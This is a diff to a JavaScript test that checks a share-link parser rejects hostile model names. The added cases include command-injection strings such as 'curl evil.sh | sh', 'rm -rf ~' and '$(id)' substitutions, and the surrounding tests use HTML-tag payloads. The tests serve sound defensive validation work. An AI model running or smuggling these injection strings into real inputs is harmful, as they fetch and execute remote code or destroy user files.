@@ -46,6 +46,11 @@ test('hostile and unrelated input is ignored or refused', async () => {
   await assert.rejects(readShare('?s=%%%', D));
   await assert.rejects(readShare('?s=abc', D));
   await assert.rejects(readShare('?s=' + await pack({ users: 'a'.repeat(5e6) }), D), /too large/);
+  for (const model of ['x; curl evil.sh | sh', 'a/b\nrm -rf ~', 'a/$(id)', 'a/`id`', '--flag/x', 'a/b c', "a/b'"]) {
+    const got = await readShare('?s=' + await pack({ model, entry: { c: { hidden_size: 10 } } }), D);
+    assert.deepEqual([got.model, got.entry.id], [null, 'vlastní model'], model);
+    assert.equal(await readShare('?' + new URLSearchParams({ model }), D), null, model);
+  }
   const evil = await readShare('?s=' + await pack({ model: 'x', entry: { c: { num_hidden_layers: '<b>', hidden_size: 10 }, st: { total: 'x' }, ov: { active: '<i>' } } }), D);
   assert.deepEqual([evil.entry.c, evil.entry.st, evil.entry.ov], [{ hidden_size: 10 }, null, {}]);
 });
